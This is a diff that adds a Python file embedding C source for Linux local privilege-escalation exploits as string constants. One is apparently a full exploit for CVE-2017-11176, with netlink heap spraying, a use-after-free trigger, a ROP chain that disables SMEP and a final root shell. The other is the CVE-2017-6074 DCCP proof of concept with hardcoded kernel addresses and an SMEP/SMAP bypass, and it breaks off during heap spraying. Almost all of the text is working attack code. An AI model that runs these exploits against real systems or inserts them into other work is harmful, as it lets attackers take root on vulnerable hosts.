+static int parse_proc_net_netlink(int **pids, size_t *nb_pids, uint32_t proto)
+{
+  int proc_fd;
+  char buf[4096];
+  int ret;
+  char *ptr;
+  char *eol_token;
+  size_t nb_bytes_read = 0;
+  size_t tot_pids = 1024;
+
+  *pids = NULL;
+  *nb_pids = 0;
+
+  if ((*pids = calloc(tot_pids, sizeof(**pids))) == NULL)
+  {
+    perror("[-] not enough memory");
+    goto fail;
+  }
+  
+  memset(buf, 0, sizeof(buf));
+  if ((proc_fd = _open("/proc/net/netlink", O_RDONLY)) < 0)
+  {
+    perror("[-] open");
+    goto fail;
+  }
+
+read_next_block:
+  if ((ret = _read(proc_fd, buf, sizeof(buf))) < 0)
+  {
+    perror("[-] read");
+    goto fail_close;
+  }
+  else if (ret == 0) // no more line to read
+  {
+    goto parsing_complete;
+  }
+
+  ptr = buf;
+
+  if (strstr(ptr, "sk") != NULL) // this is the first line
+  { 
+    if ((eol_token = strstr(ptr, "\n")) == NULL)
+    {
+      // XXX: we don't handle this case, we can't even read one line...
+      printf("[-] can't find end of first line\n");
+      goto fail_close;
+    }
+    nb_bytes_read += eol_token - ptr + 1;
+    ptr = eol_token + 1; // skip the first line
+  }
+
+parse_next_line:
+  // this is a "normal" line
+  if ((eol_token = strstr(ptr, "\n")) == NULL) // current line is incomplete
+  {
+    if (_lseek(proc_fd, nb_bytes_read, SEEK_SET) == -1)
+    {
+      perror("[-] lseek");
+      goto fail_close;
+    }
+    goto read_next_block;
+  }
+  else
+  {
+    void *cur_addr;
+    int cur_proto;
+    int cur_pid;
+
+    sscanf(ptr, "%p %d %d", &cur_addr, &cur_proto, &cur_pid);
+
+    if (cur_proto == proto)
+    {
+      if (*nb_pids >= tot_pids) // current array is not big enough, make it grow
+      {
+        tot_pids *= 2;
+        if ((*pids = realloc(*pids, tot_pids * sizeof(int))) == NULL)
+        {
+          printf("[-] not enough memory\n");
+          goto fail_close;
+        }
+      }
+
+      *(*pids + *nb_pids) = cur_pid;
+      *nb_pids = *nb_pids + 1;
+    }
+
+    nb_bytes_read += eol_token - ptr + 1;
+    ptr = eol_token + 1;
+    goto parse_next_line;
+  }
+
+parsing_complete:
+  close(proc_fd);
+  return 0;
+
+fail_close:
+  close(proc_fd);
+fail:
+  if (*pids != NULL)
+    free(*pids);
+  *nb_pids = 0;
+  return -1;
+}
+
+// ----------------------------------------------------------------------------
+
+/*
+ * Prepare multiple netlink sockets and search "adjacent" ones. Arguments
+ * @target and @guard must not be NULL.
+ *
+ * Returns 0 on success, -1 on error.
+ */
+
+static int find_netlink_candidates(struct sock_pid *target, struct sock_pid *guard)
+{
+  struct sock_pid candidates[MAX_SOCK_PID_SPRAY];
+  int *pids = NULL;
+  size_t nb_pids;
+  int i, j;
+  int nb_owned;
+  int ret = -1;
+
+  target->sock_fd = -1;
+  guard->sock_fd = -1;
+
+  // allocate a bunch of netlink sockets
+  for (i = 0; i < MAX_SOCK_PID_SPRAY; ++i)
+  {
+    if (create_netlink_candidate(&candidates[i]))
+    { 
+      printf("[-] failed to create a new candidate\n");
+      goto release_candidates;
+    }
+  }
+  printf("[+] %d candidates created\n", MAX_SOCK_PID_SPRAY);
+
+  if (parse_proc_net_netlink(&pids, &nb_pids, NETLINK_USERSOCK))
+  {
+    printf("[-] failed to parse '/proc/net/netlink'\n");
+    goto release_pids;
+  }
+  printf("[+] parsing '/proc/net/netlink' complete\n");
+
+  // find two consecutives pid that we own (slow algorithm O(N*M))
+  i = nb_pids;
+  while (--i > 0)
+  {
+    guard->pid = pids[i];
+    target->pid = pids[i - 1];
+    nb_owned = 0;
+
+    // the list is not ordered by pid, so we do a full walking
+    for (j = 0; j < MAX_SOCK_PID_SPRAY; ++j) 
+    {
+      if (candidates[j].pid == guard->pid)
+      {
+        guard->sock_fd = candidates[j].sock_fd;
+        nb_owned++;
+      }
+      else if (candidates[j].pid == target->pid)
+      {
+        target->sock_fd = candidates[j].sock_fd;
+        nb_owned++;
+      }
+
+      if (nb_owned == 2)
+        goto found;
+    }
+
+    // reset sock_fd to release them
+    guard->sock_fd = -1;
+    target->sock_fd = -1;
+  }
+
+  // we didn't found any valid candidates, release and quit
+  goto release_pids;
+
+found:
+  printf("[+] adjacent candidates found!\n");
+  ret = 0; // we succeed
+
+release_pids:
+  i = MAX_SOCK_PID_SPRAY; // reset the candidate counter for release
+  if (pids != NULL)
+    free(pids);
+
+release_candidates:
+  while (--i >= 0)
+  {
+    // do not release the target/guard sockets
+    if ((candidates[i].sock_fd != target->sock_fd) &&
+        (candidates[i].sock_fd != guard->sock_fd))
+    {
+      close(candidates[i].sock_fd);
+    }
+  }
+
+  return ret;
+} 
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+static void* unblock_thread(void *arg)
+{
+  struct unblock_thread_arg *uta = (struct unblock_thread_arg*) arg;
+  int val = 3535; // need to be different than zero
+
+  // notify the main thread that the unblock thread has been created. It *must*
+  // directly call mq_notify().
+  uta->is_ready = true; 
+
+  sleep(5); // gives some time for the main thread to block
+
+  printf("[ ][unblock] closing %d fd\n", uta->sock_fd);
+  _close(uta->sock_fd);
+
+  printf("[ ][unblock] unblocking now\n");
+  if (_setsockopt(uta->unblock_fd, SOL_NETLINK, NETLINK_NO_ENOBUFS, &val, sizeof(val)))
+    perror("[+] setsockopt");
+  return NULL;
+}
+
+// ----------------------------------------------------------------------------
+
+static int decrease_sock_refcounter(int sock_fd, int unblock_fd)
+{
+  pthread_t tid;
+  struct sigevent sigev;
+  struct unblock_thread_arg uta;
+  char sival_buffer[NOTIFY_COOKIE_LEN];
+
+  // initialize the unblock thread arguments
+  uta.sock_fd = sock_fd;
+  uta.unblock_fd = unblock_fd;
+  uta.is_ready = false;
+
+  // initialize the sigevent structure
+  memset(&sigev, 0, sizeof(sigev));
+  sigev.sigev_notify = SIGEV_THREAD;
+  sigev.sigev_value.sival_ptr = sival_buffer;
+  sigev.sigev_signo = uta.sock_fd;
+
+  printf("[ ] creating unblock thread...\n");
+  if ((errno = pthread_create(&tid, NULL, unblock_thread, &uta)) != 0)
+  {
+    perror("[-] pthread_create");
+    goto fail;
+  }
+  while (uta.is_ready == false) // spinlock until thread is created
+    ;
+  printf("[+] unblocking thread has been created!\n");
+
+  printf("[ ] get ready to block\n");
+  if ((_mq_notify((mqd_t)-1, &sigev) != -1) || (errno != EBADF))
+  {
+    perror("[-] mq_notify");
+    goto fail;
+  }
+  printf("[+] mq_notify succeed\n");
+
+  return 0;
+
+fail:
+  return -1;
+}
+
+// ----------------------------------------------------------------------------
+
+static int fill_receive_buffer(struct sock_pid *target, struct sock_pid *guard)
+{
+  char buf[1024*10];
+  int new_size = 0; // this will be reset to SOCK_MIN_RCVBUF
+
+  struct sockaddr_nl addr = {
+    .nl_family = AF_NETLINK,
+    .nl_pad = 0,
+    .nl_pid = target->pid, // use the target's pid
+    .nl_groups = 0 // no groups
+  };
+
+  struct iovec iov = {
+    .iov_base = buf,
+    .iov_len = sizeof(buf)
+  };
+
+  struct msghdr mhdr = {
+    .msg_name = &addr,
+    .msg_namelen = sizeof(addr),
+    .msg_iov = &iov,
+    .msg_iovlen = 1,
+    .msg_control = NULL,
+    .msg_controllen = 0,
+    .msg_flags = 0, 
+  };
+
+  printf("[ ] preparing blocking netlink socket\n");
+
+  if (_setsockopt(target->sock_fd, SOL_SOCKET, SO_RCVBUF, &new_size, sizeof(new_size)))
+    perror("[-] setsockopt"); // no worry if it fails, it is just an optim.
+  else
+    printf("[+] receive buffer reduced\n");
+
+  printf("[ ] flooding socket\n");
+  while (_sendmsg(guard->sock_fd, &mhdr, MSG_DONTWAIT) > 0)
+    ;
+  if (errno != EAGAIN)
+  {
+    perror("[-] sendmsg");
+    goto fail;
+  }
+  printf("[+] flood completed\n");
+
+  printf("[+] blocking socket ready\n");
+
+  return 0;
+
+fail:
+  printf("[-] failed to prepare blocking socket\n");
+  return -1;
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+// ROP-chains
+#define STORE_EAX(addr) \
+  *stack++ = POP_RDI_ADDR; \
+  *stack++ = (uint64_t)addr + 4; \
+  *stack++ = MOV_PTR_RDI_MIN4_EAX_ADDR;
+  
+#define SAVE_ESP(addr) \
+  STORE_EAX(addr);
+
+#define SAVE_RBP(addr_lo, addr_hi) \
+  *stack++ = MOV_RAX_RBP_ADDR;  \
+  STORE_EAX(addr_lo); \
+  *stack++ = SHR_RAX_16_ADDR; \
+  *stack++ = SHR_RAX_16_ADDR; \
+  STORE_EAX(addr_hi);
+
+#define CR4_TO_RAX() \
+  *stack++ = POP_RBP_ADDR; \
+  *stack   = (unsigned long) stack + 2*8; stack++; /* skip 0xdeadbeef */ \
+  *stack++ = MOV_RAX_CR4_LEAVE_ADDR; \
+  *stack++ = 0xdeadbeef;  // dummy RBP value!
+
+#define RDI_TO_CR4() \
+  *stack++ = POP_RBP_ADDR; \
+  *stack   = (unsigned long) stack + 2*8; stack++; /* skip 0xdeadbeef */ \
+  *stack++ = MOV_CR4_RDI_LEAVE_ADDR; \
+  *stack++ = 0xdeadbeef;  // dummy RBP value!
+
+#define SMEP_MASK (~((uint64_t)(1 << 20))) // 0xffffffffffefffff
+
+#define DISABLE_SMEP() \
+  CR4_TO_RAX(); \
+  *stack++ = POP_RDI_ADDR; \
+  *stack++ = SMEP_MASK; \
+  *stack++ = MOV_EDX_EDI_ADDR; \
+  *stack++ = AND_RAX_RDX_ADDR; \
+  *stack++ = MOV_EDI_EAX_ADDR; \
+  RDI_TO_CR4();
+
+#define JUMP_TO(addr) \
+  *stack++ = POP_RCX_ADDR; \
+  *stack++ = (uint64_t) addr; \
+  *stack++ = JMP_RCX_ADDR;
+  
+// ----------------------------------------------------------------------------
+
+extern void userland_entry(void); // make GCC happy
+
+static __attribute__((unused)) void wrapper(void) 
+{
+  // avoid the prologue
+  __asm__ volatile( "userland_entry:" :: );
+
+  // reconstruct original rbp/rsp
+  restored_rbp = ((saved_rbp_hi << 32) | saved_rbp_lo);
+  restored_rsp = ((saved_rbp_hi << 32) | saved_esp);
+  
+  __asm__ volatile( "movq %0, %%rax\n"
+                    "movq %%rax, %%rbp\n"
+                    :: "m"(restored_rbp)  );
+
+  __asm__ volatile( "movq %0, %%rax\n"  
+                    "movq %%rax, %%rsp\n"
+                    :: "m"(restored_rsp)  );
+
+  uint64_t ptr = (uint64_t) &payload;
+  __asm__ volatile( "movq %0, %%rax\n"
+                    "call *%%rax\n"
+                    :: "m"(ptr) );
+
+  // arbitrary call primitive requires a non-null return value (i.e. non zero RAX register)
+  __asm__ volatile( "movq $5555, %%rax\n"
+                    :: );
+
+  // avoid the epilogue and the "leave" instruction
+  __asm__ volatile( "ret" :: );
+}
+
+// ----------------------------------------------------------------------------
+
+static void build_rop_chain(uint64_t *stack)
+{
+  memset((void*)stack, 0xaa, 4096);
+
+  SAVE_ESP(&saved_esp);
+  SAVE_RBP(&saved_rbp_lo, &saved_rbp_hi);
+  DISABLE_SMEP();
+  JUMP_TO(&userland_entry);
+}
+
+// ----------------------------------------------------------------------------
+
+static int allocate_uland_structs(void)
+{
+  // arbitrary value, must not collide with already mapped memory (/proc/<PID>/maps)
+  void *starting_addr = (void*) 0x20000000;
+  size_t max_try = 10;
+
+retry:
+  if (max_try-- <= 0)
+  {
+    printf("[-] failed to allocate structures at fixed location\n");
+    return -1;
+  }
+
+  starting_addr += 4096;
+
+  g_fake_stack = (char*) _mmap(starting_addr, 4096, PROT_READ|PROT_WRITE,
+    MAP_FIXED|MAP_SHARED|MAP_ANONYMOUS|MAP_LOCKED|MAP_POPULATE, -1, 0);
+  if (g_fake_stack == MAP_FAILED)
+  {
+    perror("[-] mmap");
+    goto retry;
+  }
+
+  g_uland_wq_elt = (struct wait_queue*) _mmap(g_fake_stack + 0x100000000, 4096, PROT_READ|PROT_WRITE,
+    MAP_FIXED|MAP_SHARED|MAP_ANONYMOUS|MAP_LOCKED|MAP_POPULATE, -1, 0);
+  if (g_uland_wq_elt == MAP_FAILED)
+  {
+    perror("[-] mmap");
+    munmap((void*)g_fake_stack, 4096);
+    goto retry;
+  }
+
+  // paranoid check
+  if ((char*)g_uland_wq_elt != ((char*)g_fake_stack + 0x100000000))
+  {
+    munmap((void*)g_fake_stack, 4096);
+    munmap((void*)g_uland_wq_elt, 4096);
+    goto retry;
+  }
+
+  printf("[+] userland structures allocated:\n");
+  printf("[+] g_uland_wq_elt = %p\n", g_uland_wq_elt);
+  printf("[+] g_fake_stack   = %p\n", g_fake_stack);
+
+  return 0;
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+static bool can_use_realloc_gadget(void)
+{
+  int fd;
+  int ret;
+  bool usable = false;
+  char buf[32];
+
+  if ((fd = _open("/proc/sys/net/core/optmem_max", O_RDONLY)) < 0)
+  {
+    perror("[-] open");
+    // TODO: fallback to sysctl syscall
+    return false; // we can't conclude, try it anyway or not ?
+  }
+
+  memset(buf, 0, sizeof(buf));
+  if ((ret = _read(fd, buf, sizeof(buf))) <= 0)
+  {
+    perror("[-] read");
+    goto out;
+  }
+  printf("[ ] optmem_max = %s", buf);
+
+  if (atol(buf) > 512) // only test if we can use the kmalloc-1024 cache
+    usable = true;
+
+out:
+  _close(fd);
+  return usable;
+}
+
+// ----------------------------------------------------------------------------
+
+static int init_realloc_data(void)
+{
+  struct cmsghdr *first;
+  int* pid = (int*)&g_realloc_data[NLK_PID_OFFSET];
+  void** groups = (void**)&g_realloc_data[NLK_GROUPS_OFFSET];
+  struct wait_queue_head *nlk_wait = (struct wait_queue_head*) &g_realloc_data[NLK_WAIT_OFFSET];
+
+  memset((void*)g_realloc_data, 'A', sizeof(g_realloc_data));
+
+  // necessary to pass checks in __scm_send()
+  first = (struct cmsghdr*) &g_realloc_data;
+  first->cmsg_len = sizeof(g_realloc_data);
+  first->cmsg_level = 0; // must be different than SOL_SOCKET=1 to "skip" cmsg
+  first->cmsg_type = 1; // <---- ARBITRARY VALUE
+
+  // used by reallocation checker
+  *pid = MAGIC_NL_PID;
+  *groups = MAGIC_NL_GROUPS;
+
+  // the first element in nlk's wait queue is our userland element (task_list field!)
+  BUILD_BUG_ON(offsetof(struct wait_queue_head, task_list) != WQ_HEAD_TASK_LIST_OFFSET);
+  nlk_wait->slock = 0;
+  nlk_wait->task_list.next = (struct list_head*)&g_uland_wq_elt->task_list;
+  nlk_wait->task_list.prev = (struct list_head*)&g_uland_wq_elt->task_list;
+
+  // initialise the "fake" second element (because of list_for_each_entry_safe())
+  g_fake_next_elt.next = (struct list_head*)&g_fake_next_elt; // point to itself
+  g_fake_next_elt.prev = (struct list_head*)&g_fake_next_elt; // point to itself
+
+  // initialise the userland wait queue element
+  BUILD_BUG_ON(offsetof(struct wait_queue, func) != WQ_ELMT_FUNC_OFFSET);
+  BUILD_BUG_ON(offsetof(struct wait_queue, task_list) != WQ_ELMT_TASK_LIST_OFFSET);
+  g_uland_wq_elt->flags = WQ_FLAG_EXCLUSIVE; // set to exit after the first arbitrary call
+  g_uland_wq_elt->private = NULL; // unused
+  g_uland_wq_elt->func = (wait_queue_func_t) XCHG_EAX_ESP_ADDR; // <----- arbitrary call! 
+  g_uland_wq_elt->task_list.next = (struct list_head*)&g_fake_next_elt;
+  g_uland_wq_elt->task_list.prev = (struct list_head*)&g_fake_next_elt;
+  printf("[+] g_uland_wq_elt.func = %p\n", g_uland_wq_elt->func);
+
+  return 0;
+}
+
+// ----------------------------------------------------------------------------
+
+static bool check_realloc_succeed(int sock_fd, int magic_pid, unsigned long magic_groups)
+{
+  struct sockaddr_nl addr;
+  size_t addr_len = sizeof(addr);
+
+  memset(&addr, 0, sizeof(addr));
+  // this will invoke "netlink_getname()" (uncontrolled read)
+  if (_getsockname(sock_fd, &addr, &addr_len))
+  {
+    perror("[-] getsockname");
+    goto fail;
+  }
+  printf("[ ] addr_len = %lu\n", addr_len);
+  printf("[ ] addr.nl_pid = %d\n", addr.nl_pid);
+  printf("[ ] magic_pid = %d\n", magic_pid);
+
+  if (addr.nl_pid != magic_pid)
+  {
+    printf("[-] magic PID does not match!\n");
+    goto fail;
+  }
+
+  if (addr.nl_groups != magic_groups) 
+  {
+    printf("[-] groups pointer does not match!\n");
+    goto fail;
+  }
+
+  return true;
+  
+fail:
+  printf("[-] failed to check realloc success status!\n");
+  return false;
+}
+
+
+// ----------------------------------------------------------------------------
+
+static int init_unix_sockets(struct realloc_thread_arg * rta)
+{
+  struct timeval tv;
+  static int sock_counter = 0;
+
+  if (((rta->recv_fd = _socket(AF_UNIX, SOCK_DGRAM, 0)) < 0) ||
+      ((rta->send_fd = _socket(AF_UNIX, SOCK_DGRAM, 0)) < 0))
+  {
+    perror("[-] socket");
+    goto fail;
+  }
+
+  // bind an "abstract" socket (first byte is NULL)
+  memset(&rta->addr, 0, sizeof(rta->addr));
+  rta->addr.sun_family = AF_UNIX;
+  sprintf(rta->addr.sun_path + 1, "sock_%lx_%d", _gettid(), ++sock_counter);
+  if (_bind(rta->recv_fd, (struct sockaddr*)&rta->addr, sizeof(rta->addr)))
+  {
+    perror("[-] bind");
+    goto fail;
+  }
+
+  if (_connect(rta->send_fd, (struct sockaddr*)&rta->addr, sizeof(rta->addr)))
+  {
+    perror("[-] connect");
+    goto fail;
+  }
+
+  // set the timeout value to MAX_SCHEDULE_TIMEOUT
+  memset(&tv, 0, sizeof(tv));
+  if (_setsockopt(rta->recv_fd, SOL_SOCKET, SO_SNDTIMEO, &tv, sizeof(tv)))
+  {
+    perror("[-] setsockopt");
+    goto fail;
+  }
+
+  return 0;
+
+fail:
+  // TODO: release everything
+  printf("[-] failed to initialize UNIX sockets!\n");
+  return -1;
+}
+
+// ----------------------------------------------------------------------------
+
+static void* realloc_thread(void *arg)
+{
+  struct realloc_thread_arg *rta = (struct realloc_thread_arg*) arg;
+  struct msghdr mhdr;
+  char buf[200];
+
+  // initialize msghdr
+  struct iovec iov = {
+    .iov_base = buf,
+    .iov_len = sizeof(buf),
+  };
+  memset(&mhdr, 0, sizeof(mhdr));
+  mhdr.msg_iov = &iov;
+  mhdr.msg_iovlen = 1;
+
+  // the thread should inherit main thread cpumask, better be sure and redo-it!
+  if (migrate_to_cpu0())
+    goto fail;
+
+  // make it block
+  while (_sendmsg(rta->send_fd, &mhdr, MSG_DONTWAIT) > 0)
+    ;
+  if (errno != EAGAIN)
+  { 
+    perror("[-] sendmsg");
+    goto fail;
+  }
+
+  // use the arbitrary data now
+  iov.iov_len = 16; // don't need to allocate lots of memory now
+  mhdr.msg_control = (void*)g_realloc_data; // use the ancillary data buffer
+  mhdr.msg_controllen = sizeof(g_realloc_data);
+
+  g_nb_realloc_thread_ready++;
+
+  while (!g_realloc_now) // spinlock until the big GO!
+    ;
+
+  // the next call should block while "reallocating"
+  if (_sendmsg(rta->send_fd, &mhdr, 0) < 0)
+  {
+    perror("[-] sendmsg");
+    goto fail;
+  }
+
+  return NULL;
+
+fail:
+  printf("[-] REALLOC THREAD FAILURE!!!\n");
+  return NULL;
+}
+
+// ----------------------------------------------------------------------------
+
+static int init_reallocation(struct realloc_thread_arg *rta, size_t nb_reallocs)
+{
+  int thread = 0;
+  int ret = -1;
+
+  if (!can_use_realloc_gadget())
+  {
+    printf("[-] can't use the 'ancillary data buffer' reallocation gadget!\n");
+    goto fail;
+  }
+  printf("[+] can use the 'ancillary data buffer' reallocation gadget!\n");
+
+  if (init_realloc_data())
+  {
+    printf("[-] failed to initialize reallocation data!\n");
+    goto fail;
+  }
+  printf("[+] reallocation data initialized!\n");
+
+  printf("[ ] initializing reallocation threads, please wait...\n");
+  for (thread = 0; thread < nb_reallocs; ++thread)
+  {
+    if (init_unix_sockets(&rta[thread]))
+    {
+      printf("[-] failed to init UNIX sockets!\n");
+      goto fail;
+    }
+
+    if ((ret = pthread_create(&rta[thread].tid, NULL, realloc_thread, &rta[thread])) != 0)
+    {
+      perror("[-] pthread_create");
+      goto fail;
+    }
+  }
+
+  // wait until all threads have been created
+  while (g_nb_realloc_thread_ready < nb_reallocs)
+    _sched_yield(); // don't run me, run the reallocator threads!
+
+  printf("[+] %lu reallocation threads ready!\n", nb_reallocs);
+
+  return 0;
+
+fail:
+  printf("[-] failed to initialize reallocation\n");
+  return -1;
+}
+
+// ----------------------------------------------------------------------------
+
+// keep this inlined, we can't loose any time (critical path)
+static inline __attribute__((always_inline)) void realloc_NOW(void)
+{
+  g_realloc_now = 1;
+  _sched_yield(); // don't run me, run the reallocator threads!
+  sleep(5);
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+
+int main(void)
+{
+  int sock_fd2 = -1;
+  int val;
+  struct realloc_thread_arg rta[NB_REALLOC_THREADS];
+
+  printf("[ ] -={ CVE-2017-11176 Exploit }=-\n");
+
+  if (migrate_to_cpu0())
+  {
+    printf("[-] failed to migrate to CPU#0\n");
+    goto fail;
+  }
+  printf("[+] successfully migrated to CPU#0\n");
+
+  if (allocate_uland_structs())
+  {
+    printf("[-] failed to allocate userland structures!\n");
+    goto fail;
+  }
+
+  build_rop_chain((uint64_t*)g_fake_stack);
+  printf("[+] ROP-chain ready\n");
+
+  memset(rta, 0, sizeof(rta));
+  if (init_reallocation(rta, NB_REALLOC_THREADS))
+  {
+    printf("[-] failed to initialize reallocation!\n");
+    goto fail;
+  }
+  printf("[+] reallocation ready!\n");
+
+  if (find_netlink_candidates(&g_target, &g_guard))
+  {
+    printf("[-] failed to find netlink candidates\n");
+    goto fail;
+  }
+  printf("[+] netlink candidates ready:\n");
+  printf("[+] target.pid = %d\n", g_target.pid);
+  printf("[+] guard.pid  = %d\n", g_guard.pid);
+
+  if (fill_receive_buffer(&g_target, &g_guard))
+    goto fail;
+
+  if (((unblock_fd = _dup(g_target.sock_fd)) < 0) ||
+      ((sock_fd2 = _dup(g_target.sock_fd)) < 0))
+  {
+    perror("[-] dup");
+    goto fail;
+  }
+  printf("[+] netlink fd duplicated (unblock_fd=%d, sock_fd2=%d)\n", unblock_fd, sock_fd2);
+
+  // trigger the bug twice AND immediatly realloc!
+  if (decrease_sock_refcounter(g_target.sock_fd, unblock_fd) ||
+      decrease_sock_refcounter(sock_fd2, unblock_fd))
+  {
+    goto fail;
+  }
+  realloc_NOW();
+
+  // close it before invoking the arbitrary call
+  close(g_guard.sock_fd);
+  printf("[+] guard socket closed\n");
+
+  if (!check_realloc_succeed(unblock_fd, MAGIC_NL_PID, MAGIC_NL_GROUPS))
+  {
+    printf("[-] reallocation failed!\n");
+    // TODO: retry the exploit
+    goto fail;
+  }
+  printf("[+] reallocation succeed! Have fun :-)\n");
+
+
+  // trigger the arbitrary call primitive
+  printf("[ ] invoking arbitrary call primitive...\n");
+  val = 3535; // need to be different than zero
+  if (_setsockopt(unblock_fd, SOL_NETLINK, NETLINK_NO_ENOBUFS, &val, sizeof(val)))
+  {
+    perror("[-] setsockopt");
+    goto fail;
+  }
+  printf("[+] arbitrary call succeed!\n");
+
+  printf("[+] exploit complete!\n");
+
+  printf("[ ] popping shell now!\n");
+  char* shell = "/bin/bash";
+  char* args[] = {shell, "-i", NULL};
+  execve(shell, args, NULL);
+
+  return 0;
+
+fail:
+  printf("[-] exploit failed!\n");
+  PRESS_KEY();
+  return -1;
+}
+
+// ============================================================================
+// ----------------------------------------------------------------------------
+// ============================================================================
+'''
+
+# CVE_2017_6074_C
+# Sumber: xairy/kernel-exploits CVE-2017-6074/poc.c
+CVE_2017_6074_C = r'''// A proof-of-concept local root exploit for CVE-2017-6074.
+// Includes a semireliable SMAP/SMEP bypass.
+// Tested on 4.4.0-62-generic #83-Ubuntu kernel.
+// https://github.com/xairy/kernel-exploits/tree/master/CVE-2017-6074
+//
+// Usage:
+// $ gcc poc.c -o pwn
+// $ ./pwn
+// [.] namespace sandbox setup successfully
+// [.] disabling SMEP & SMAP
+// [.] scheduling 0xffffffff81064550(0x406e0)
+// [.] waiting for the timer to execute
+// [.] done
+// [.] SMEP & SMAP should be off now
+// [.] getting root
+// [.] executing 0x402043
+// [.] done
+// [.] should be root now
+// [.] checking if we got root
+// [+] got r00t ^_^
+// [!] don't kill the exploit binary, the kernel will crash
+// # cat /etc/shadow
+// ...
+// daemon:*:17149:0:99999:7:::
+// bin:*:17149:0:99999:7:::
+// sys:*:17149:0:99999:7:::
+// sync:*:17149:0:99999:7:::
+// games:*:17149:0:99999:7:::
+// ...
+//
+// Andrey Konovalov <andreyknvl@gmail.com>
+
+#define _GNU_SOURCE
+
+#include <errno.h>
+#include <fcntl.h>
+#include <stdarg.h>
+#include <stdbool.h>
+#include <stddef.h>
+#include <stdint.h>
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+
+#include <sched.h>
+
+#include <sys/socket.h>
+#include <sys/syscall.h>
+#include <sys/types.h>
+#include <sys/wait.h>
+
+#include <arpa/inet.h>
+#include <linux/if_packet.h>
+#include <netinet/if_ether.h>
+
+#define SMEP_SMAP_BYPASS	1
+
+// Needed for local root.
+#define COMMIT_CREDS		0xffffffff810a2840L
+#define PREPARE_KERNEL_CRED	0xffffffff810a2c30L
+#define SHINFO_OFFSET		1728
+
+// Needed for SMEP_SMAP_BYPASS.
+#define NATIVE_WRITE_CR4	0xffffffff81064550ul
+#define CR4_DESIRED_VALUE	0x406e0ul
+#define TIMER_OFFSET		(728 + 48 + 104)
+
+#define KMALLOC_PAD 128
+#define KMALLOC_WARM 32
+#define CATCH_FIRST 6
+#define CATCH_AGAIN 16
+#define CATCH_AGAIN_SMALL 64
+
+// Port is incremented on each use.
+static int port = 11000;
+
+void debug(const char *msg) {
+/*
+	char buffer[32];
+	snprintf(&buffer[0], sizeof(buffer), "echo '%s' > /dev/kmsg\n", msg);
+	system(buffer);
+*/
+}
+
+// * * * * * * * * * * * * * * Kernel structs * * * * * * * * * * * * * * * *
+
+struct ubuf_info {
+	uint64_t callback;		// void (*callback)(struct ubuf_info *, bool)
+	uint64_t ctx;			// void *
+	uint64_t desc;			// unsigned long
+};
+
+struct skb_shared_info {
+	uint8_t  nr_frags;		// unsigned char
+	uint8_t  tx_flags;		// __u8
+	uint16_t gso_size;		// unsigned short
+	uint16_t gso_segs;		// unsigned short
+	uint16_t gso_type;		// unsigned short
+	uint64_t frag_list;		// struct sk_buff *
+	uint64_t hwtstamps;		// struct skb_shared_hwtstamps
+	uint32_t tskey;			// u32
+	uint32_t ip6_frag_id;		// __be32
+	uint32_t dataref;		// atomic_t
+	uint64_t destructor_arg;	// void *
+	uint8_t  frags[16][17];		// skb_frag_t frags[MAX_SKB_FRAGS];
+};
+
+struct ubuf_info ui;
+
+void init_skb_buffer(char* buffer, void *func) {
+	memset(&buffer[0], 0, 2048);
+
+	struct skb_shared_info *ssi = (struct skb_shared_info *)&buffer[SHINFO_OFFSET];
+
+	ssi->tx_flags = 0xff;
+	ssi->destructor_arg = (uint64_t)&ui;
+	ssi->nr_frags = 0;
+	ssi->frag_list = 0;
+
+	ui.callback = (unsigned long)func;
+}
+
+struct timer_list {
+	void		*next;
+	void		*prev;
+	unsigned long	expires;
+	void		(*function)(unsigned long);
+	unsigned long	data;
+	unsigned int	flags;
+	int		slack;
+};
+
+void init_timer_buffer(char* buffer, void *func, unsigned long arg) {
+	memset(&buffer[0], 0, 2048);
+
+	struct timer_list* timer = (struct timer_list *)&buffer[TIMER_OFFSET];
+
+	timer->next = 0;
+	timer->prev = 0;
+	timer->expires = 4294943360;
+	timer->function = func;
+	timer->data = arg;
+	timer->flags = 1;
+	timer->slack = -1;
+}
+
+// * * * * * * * * * * * * * * * Trigger * * * * * * * * * * * * * * * * * *
+
+struct dccp_handle {
+	struct sockaddr_in6 sa;
+	int s1;
+	int s2;
+};
+
+void dccp_init(struct dccp_handle *handle, int port) {
+	handle->sa.sin6_family = AF_INET6;
+	handle->sa.sin6_port = htons(port);
+	inet_pton(AF_INET6, "::1", &handle->sa.sin6_addr);
+	handle->sa.sin6_flowinfo = 0;
+	handle->sa.sin6_scope_id = 0;
+
+	handle->s1 = socket(PF_INET6, SOCK_DCCP, IPPROTO_IP);
+	if (handle->s1 == -1) {
+		perror("socket(SOCK_DCCP)");
+		exit(EXIT_FAILURE);
+	}
+
+	int rv = bind(handle->s1, &handle->sa, sizeof(handle->sa));
+	if (rv != 0) {
+		perror("bind()");
+		exit(EXIT_FAILURE);
+	}
+
+	rv = listen(handle->s1, 0x9);
+	if (rv != 0) {
+		perror("listen()");
+		exit(EXIT_FAILURE);
+	}
+
+	int optval = 8;
+	rv = setsockopt(handle->s1, IPPROTO_IPV6, IPV6_RECVPKTINFO,
+			&optval, sizeof(optval));
+	if (rv != 0) {
+		perror("setsockopt(IPV6_RECVPKTINFO)");
+		exit(EXIT_FAILURE);
+	}
+
+	handle->s2 = socket(PF_INET6, SOCK_DCCP, IPPROTO_IP);
+	if (handle->s1 == -1) {
+		perror("socket(SOCK_DCCP)");
+		exit(EXIT_FAILURE);
+	}
+}
+
+void dccp_kmalloc_kfree(struct dccp_handle *handle) {
+	int rv = connect(handle->s2, &handle->sa, sizeof(handle->sa));
+	if (rv != 0) {
+		perror("connect(SOCK_DCCP)");
+		exit(EXIT_FAILURE);
+	}
+}
+
+void dccp_kfree_again(struct dccp_handle *handle) {
+	int rv = shutdown(handle->s1, SHUT_RDWR);
+	if (rv != 0) {
+		perror("shutdown(SOCK_DCCP)");
+		exit(EXIT_FAILURE);
+	}
+}
+
+void dccp_destroy(struct dccp_handle *handle) {
+	close(handle->s1);
+	close(handle->s2);
+}
+
+// * * * * * * * * * * * * * * Heap spraying * * * * * * * * * * * * * * * * *
+
+struct udp_fifo_handle {
+	int fds[2];
+};
+
+void udp_fifo_init(struct udp_fifo_handle* handle) {
